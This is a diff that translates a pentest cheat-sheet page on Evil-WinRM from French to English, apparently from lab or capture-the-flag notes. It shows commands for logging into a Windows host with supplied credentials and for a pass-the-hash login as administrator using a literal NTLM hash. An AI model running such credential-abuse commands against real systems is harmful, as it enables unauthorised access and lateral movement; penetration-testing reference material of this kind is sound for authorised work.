@@ -2,11 +2,11 @@
 icon: windows
 ---
 
-# Evil-WinRM - Identifiants
+# Evil-WinRM - Credentials
 
-### **Evil-WinRM - Utilisation des identifiants**
+### **Evil-WinRM - Credentialed Access**
 
-Se connecter à un système distant via **Evil-WinRM** en utilisant des identifiants spécifiés.
+Connect to a remote system via **Evil-WinRM** using specified credentials.
 
 ```bash
 evil-winrm -i 10.10.11.152 -u '<user>' -p '<password>' -S
@@ -14,9 +14,9 @@ evil-winrm -i 10.10.11.152 -u '<user>' -p '<password>' -S
 
 <figure><img src="../../.gitbook/assets/image (1613).png" alt=""><figcaption></figcaption></figure>
 
-### **Pass-the-Hash avec Evil-WinRM**
+### **Pass-the-Hash with Evil-WinRM**
 
-Maintenant que vous avez le hachage, vous pouvez l'utiliser pour effectuer un "Pass-the-Hash" et vous connecter à la machine cible en utilisant `evil-winrm` :
+Once the hash is available, use it for Pass-the-Hash authentication and connect to the target with `evil-winrm`:
 
 ```bash
 evil-winrm  -i 10.10.11.35 -u administrator -H 2b87e7c93a3e8a0ea4a581937016f341
